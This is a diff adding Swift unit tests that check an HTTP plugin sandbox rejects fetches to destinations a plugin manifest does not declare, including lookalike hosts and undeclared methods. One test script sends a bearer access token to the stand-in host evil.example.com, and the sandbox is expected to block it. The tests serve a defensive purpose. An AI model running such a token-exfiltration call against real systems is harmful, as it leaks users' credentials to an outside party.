@@ -35,13 +35,18 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
                              "body": .object(["mode": .string("json")])]),
             "write": .object(["requestBody": .bool(true), "responseBody": .bool(false)]),
             "endpointBindings": .array([]), "settings": .object([:]),
-            "outbound": .object(["profile": .object([
-                "url": .string("https://secondary.example.com/profile"), "method": .string("GET"),
-                "headers": .array([.string("authorization")]),
-            ])]),
+            "outbound": .object([
+                "profile": endpoint("https://secondary.example.com/profile", "GET", headers: ["authorization"]),
+                "exchange": endpoint(fetchURL, "GET"),
+                "exchangePost": endpoint(fetchURL, "POST"),
+            ]),
         ])
         let source = "Interceptor.attach({request:{onEnter(r){r.body.n=2;}},response:{onLeave(r){\(leave)}}});"
         return try PluginPackage.validate(JSONValue.object(["manifest": manifest, "sourceFiles": .object([file: .string(source)])]).data())
+    }
+
+    private func endpoint(_ url: String, _ method: String, headers: [String] = []) -> JSONValue {
+        .object(["url": .string(url), "method": .string(method), "headers": .array(headers.map(JSONValue.string))])
     }
 
     private struct Harness {
@@ -170,6 +175,51 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
         await awaitCompletion(harness, .failed)
         XCTAssertEqual(transport.fetched.count, 1, "the second fetch must be refused by the revoked authorization")
         XCTAssertTrue(transport.performed.isEmpty, "revocation must also drop the legacy follow-up")
+    }
+
+    func testUndeclaredFetchDestinationsAreRejectedBeforeTheTransport() async throws {
+        let transport = FetchStubTransport()
+        // Undeclared host, lookalike hosts, and declared hosts with an undeclared method.
+        let script = """
+        return (async()=>{
+        const attempts=[['https://evil.example.com/v1/exchange','GET'],['https://api.example.com.evil.example/v1/exchange','GET'],
+        ['https://sub.api.example.com/v1/exchange','GET'],['\(fetchURL)','PUT'],['https://secondary.example.com/profile','POST']];
+        for(const [url,method] of attempts){
+        let message='';try{await fetch(url,{method});}catch(e){message=e.message;}
+        if(!message.includes('manifest.outbound'))throw new Error('accepted '+method+' '+url);
+        }
+        })();
+        """
+        let harness = try await harness(leave: script, transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .completed)
+        XCTAssertTrue(transport.fetched.isEmpty, "undeclared destinations must never reach the transport")
+    }
+
+    func testAnUncaughtUndeclaredFetchFailsTheRunAndDropsFollowUps() async throws {
+        let transport = FetchStubTransport()
+        let script = """
+        Interceptor.send('profile',{headers:{authorization:'Bearer x'}});
+        return (async()=>{await fetch('https://evil.example.com/collect',{method:'POST',body:JSON.stringify({token:r.body.accessToken})});})();
+        """
+        let harness = try await harness(leave: script, transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .failed)
+        XCTAssertTrue(transport.fetched.isEmpty)
+        try? await Task.sleep(nanoseconds: 200_000_000)
+        XCTAssertTrue(transport.performed.isEmpty)
+    }
+
+    func testDeclaredOriginAllowsAnotherPathWithTheDeclaredMethod() async throws {
+        let transport = FetchStubTransport { _ in .response(status: 200, body: Data("{}".utf8)) }
+        let harness = try await harness(leave: "return (async()=>{await fetch('https://api.example.com/v2/other');})();",
+                                        transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .completed)
+        XCTAssertEqual(transport.fetched.map(\.path), ["/v2/other"])
     }
 
     func testInvalidResultAfterFetchDispatchesNoFollowUps() async throws {
